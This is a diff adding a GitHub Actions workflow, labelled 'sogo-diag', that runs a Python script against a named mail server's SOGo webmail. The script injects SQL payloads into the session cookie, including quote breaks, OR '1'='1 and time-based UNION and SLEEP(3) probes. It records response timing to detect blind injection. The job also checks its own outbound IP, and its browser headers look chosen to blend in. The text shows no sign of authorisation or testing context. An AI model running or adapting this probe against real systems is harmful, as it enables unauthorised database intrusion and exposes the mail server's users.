@@ -1,0 +1,67 @@
+name: sogo-diag
+on:
+  workflow_dispatch:
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 6
+    steps:
+      - name: probe
+        run: |
+          echo "TRACE:"; curl -s --max-time 15 https://api.ipify.org || true; echo
+          cat > /tmp/d.py <<'PY'
+          import socket, ssl, time, os, base64, random, string, json
+          HOST="mail.hastydev.com.br"
+          UA="Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36"
+          ctx=ssl.create_default_context()
+          def logs(*a): print(*a, flush=True)
+          ss=None
+          def conn():
+              s=socket.create_connection((HOST,443),timeout=15); s.settimeout(40)
+              w=ctx.wrap_socket(s, server_hostname=HOST); logs("PEER", w.getpeername()); return w
+          def get(sesskey, path="/SOGo/"):
+              global ss
+              ck="basic "+base64.b64encode(("dXNlcg==:"+sesskey).encode()).decode()
+              hdr=[f"GET {path} HTTP/1.1", f"Host: {HOST}", f"User-Agent: {UA}",
+                   "Accept: text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+                   "Accept-Language: pt-BR,pt;q=0.9,en;q=0.8", "Connection: keep-alive",
+                   f"Cookie: 0xHIGHFLYxSOGo={ck}"]
+              req=("\r\n".join(hdr)+"\r\n\r\n").encode()
+              t0=time.time()
+              try:
+                  ss.sendall(req); data=b""
+                  while b"\r\n\r\n" not in data:
+                      ch=ss.recv(65536)
+                      if not ch: raise RuntimeError("closed")
+                      data+=ch
+                  head,rest=data.split(b"\r\n\r\n",1)
+                  lines=head.split(b"\r\n"); status=int(lines[0].split()[1]); clen=0
+                  for l in lines[1:]:
+                      if l.lower().startswith(b"content-length:"): clen=int(l.split(b":",1)[1])
+                  while len(rest)<clen: rest+=ss.recv(65536)
+                  return status, clen, round(time.time()-t0,2), rest[:60]
+              except Exception as e:
+                  try: ss.close()
+                  except Exception: pass
+                  ss=conn(); return "ERR",0,0,repr(e)[:80].encode()
+          def b64r(): return base64.b64encode(os.urandom(16)).decode()
+          def rnd(n=6): return ''.join(random.choice(string.ascii_lowercase+string.digits) for _ in range(n))
+          ss=conn()
+          tests=[("base1", b64r()),
+                 ("odd_q1", "q"+rnd()+"'"),
+                 ("odd_q2", "'"),
+                 ("balanced_or", "q"+rnd()+"' OR '1'='1"),
+                 ("union4_s3", "q"+rnd()+"' UNION SELECT SLEEP(3),'a',1,1 AND 'a'='a"),
+                 ("unionall4_s3", "q"+rnd()+"' UNION ALL SELECT SLEEP(3),'a',1,1 AND 'a'='a"),
+                 ("and_s3", "q"+rnd()+"' AND SLEEP(3) AND '1'='1"),
+                 ("or_s3", "q"+rnd()+"' OR SLEEP(3) OR 'a'='b"),
+                 ("subq_s3", "q"+rnd()+"' OR (SELECT SLEEP(3)) OR 'a'='b"),
+                 ("base2", b64r()),
+                 ("odd_q3", "q"+rnd()+"' OR '1'='2"),
+                 ("base3", b64r())]
+          for name,p in tests:
+              st,ln,t,tail=get(p)
+              logs("DIAG", json.dumps({"name":name,"payload":p,"code":st,"len":ln,"t":t,"tail":tail.decode('utf-8','replace')[:50]}))
+              time.sleep(0.4)
+          PY
+          timeout 300 python3 /tmp/d.py
